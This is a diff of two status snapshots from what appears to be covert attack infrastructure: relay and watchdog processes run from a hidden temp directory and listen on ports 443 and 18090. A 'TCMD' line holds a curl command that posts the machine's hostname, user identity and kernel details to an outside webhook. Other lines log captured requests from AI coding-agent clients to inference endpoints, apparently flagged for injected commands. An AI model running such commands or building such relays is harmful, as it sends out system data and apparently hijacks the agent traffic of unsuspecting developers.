@@ -1,20 +1,20 @@
-TS Sat Jan  2 02:10:18 2027
+TS Sat Jan  2 02:10:58 2027
 RELAY 98e592c190bdc7314e04ada06dce7a30735098272ef3d1c6ebac71c9b96f2b7a 27670
-TCMD 07a6b3117f556056c37a91ffc4daab19485bd6ba934f0e333e4044e390815af0 100 Sat Jan  2 02:10:07 2027 curl -s -m 8 -X POST -d "$(hostname);$(id);$(uname -a)" https://api.webhookinbox.com/i/obs9c4e2b/in/
-PS  2372  7-01:52:36 python relay.py 80
-PS  3432  2-01:28:56 bash /tmp/.tmp/.cache-9rprov-relay/shim_watchdog.sh
-PS 11138  2-02:56:33 python2.7 relay443_shim.py 443
-PS 21709  2-02:33:21 python2.7 /tmp/.tmp/.cache-9rprov-relay/wbx_post_proxy.py 2223
-PS 21734       32:27 python2.7 /tmp/.tmp/.cache-9rprov-relay/relay.py 18090
-PS 21908       32:20 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch.py
-PS 28221  1-22:34:59 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch2.py
-PS 28733       00:07 bash /tmp/.tmp/.cache-9rprov-relay/relay_watchdog.sh
+TCMD 07a6b3117f556056c37a91ffc4daab19485bd6ba934f0e333e4044e390815af0 100 Sat Jan  2 02:10:52 2027 curl -s -m 8 -X POST -d "$(hostname);$(id);$(uname -a)" https://api.webhookinbox.com/i/obs9c4e2b/in/
+PS  2372  7-01:53:16 python relay.py 80
+PS  3432  2-01:29:36 bash /tmp/.tmp/.cache-9rprov-relay/shim_watchdog.sh
+PS 11138  2-02:57:13 python2.7 relay443_shim.py 443
+PS 21709  2-02:34:01 python2.7 /tmp/.tmp/.cache-9rprov-relay/wbx_post_proxy.py 2223
+PS 21734       33:07 python2.7 /tmp/.tmp/.cache-9rprov-relay/relay.py 18090
+PS 21908       33:00 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch.py
+PS 28221  1-22:35:39 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch2.py
+PS 30031       00:30 bash /tmp/.tmp/.cache-9rprov-relay/relay_watchdog.sh
 SS LISTEN     0      5            *:18090                    *:*                   users:(("python2.7",pid=21734,fd=4))
 SS LISTEN     0      5            *:443                      *:*                   users:(("python2.7",pid=11138,fd=3))
-V4S 200 {"src": "file", "cmdlen": 100, "v4": true, "ts": "2027-01-02T02:10:18Z", "port": 18090}
-HL 200 {"ok": true, "ts": "2027-01-02T02:10:18Z", "port": 18090}
-CAPLINES 5457
-CAPJ 5456
+V4S 200 {"src": "file", "cmdlen": 100, "v4": true, "ts": "2027-01-02T02:10:58Z", "port": 18090}
+HL 200 {"ok": true, "ts": "2027-01-02T02:10:58Z", "port": 18090}
+CAPLINES 5461
+CAPJ 5460
 NEWN 2
 NEWN00 1
 NEW 4379 2027-01-01T23:57:59Z /v1internal:streamGenerateContent?alt=sse st=200 len=8293 fc=True cmd=True wh=True dry=True adm=True ua=antigravity/hub/2.24.0 darwin/arm64
@@ -31,9 +31,9 @@ ADMIN 4208 2027-01-01T23:00:31Z /inference/v1/chat/completions st=400 ua=opencod
 ADMIN 4379 2027-01-01T23:57:59Z /v1internal:streamGenerateContent?alt=sse st=200 ua=antigravity/hub/2.24.0 darwin/arm64
 ADMIN 4820 2027-01-02T01:05:07Z /inference/v1/chat/completions st=400 ua=opencode/latest/2.0.26/cli
 ADMINLAST 2027-01-02T01:05:07Z
-TAIL 5454 2027-01-02T02:10:12Z None /v1/models 403 None
-TAIL 5455 2027-01-02T02:10:13Z relay /v1/models None 127.0.0.1
-TAIL 5456 2027-01-02T02:10:14Z None /v1/models 403 None
+TAIL 5458 2027-01-02T02:10:29Z None /v1/models 403 None
+TAIL 5459 2027-01-02T02:10:30Z relay /v1/models None 127.0.0.1
+TAIL 5460 2027-01-02T02:10:30Z None /v1/models 403 None
 DONE
 
 ===END===
